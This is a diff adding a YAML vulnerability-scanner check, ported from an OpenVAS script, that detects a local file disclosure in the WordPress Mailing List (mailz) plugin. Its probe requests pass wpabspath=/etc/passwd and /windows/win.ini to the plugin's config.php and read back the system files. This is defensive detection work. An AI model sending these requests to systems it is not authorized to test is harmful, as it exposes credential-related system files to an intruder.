@@ -1,0 +1,101 @@
+# WordPress Mailing List plugin (mailz) wpabspath local file disclosure (no CVE)
+#
+# wp-content/plugins/mailz/lists/config/config.php includes the file named by the wpabspath parameter, so
+# wpabspath=/etc/passwd shows the file (Mailing List 1.3.2).
+#
+# Detection (QoD 75), under the web root, /wordpress and /wp:
+#   1. The request with wpabspath=/etc/passwd (or /windows/win.ini) returns the file (the NVT's check).
+#   2. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_wordpress_49691.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.103267); improvement: nonexistent-file control, read-only proof (no remote inclusion).
+uid: b22b4206-6699-4f4b-aac4-4dfa95c2ef88
+name: "WordPress Mailing List plugin wpabspath local file disclosure"
+description: |
+  The Mailing List (mailz) plugin for WordPress includes the file named by the wpabspath parameter of its
+  lists/config/config.php script without sanitising it, so local files can be read.
+
+  This check requests config.php under the web root, /wordpress and /wp with wpabspath set to /etc/passwd or
+  /windows/win.ini and reports the plugin when the reply holds the file. The same request for a file that cannot
+  exist must not return one. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, mailz, mailing-list, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=wordpress+mailz"
+  # OpenVAS/Greenbone NASL 2011/gb_wordpress_49691.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/mailz/lists/config/config.php?wpabspath=/etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/mailz/lists/config/config.php?wpabspath=/windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'pw.connected || wi.connected'
+    send: "GET {{dir}}/wp-content/plugins/mailz/lists/config/config.php?wpabspath=/etc/{{g.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "WordPress Mailing List plugin wpabspath local file disclosure"
+        description: "config.php of the Mailing List plugin returned a local file for the wpabspath parameter, while the same request for a file that does not exist did not."
+        remediation: "Remove or update the Mailing List (mailz) plugin."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/wp-content/plugins/mailz/lists/config/config.php?wpabspath=/etc/passwd returned a local file"
+      stop: true
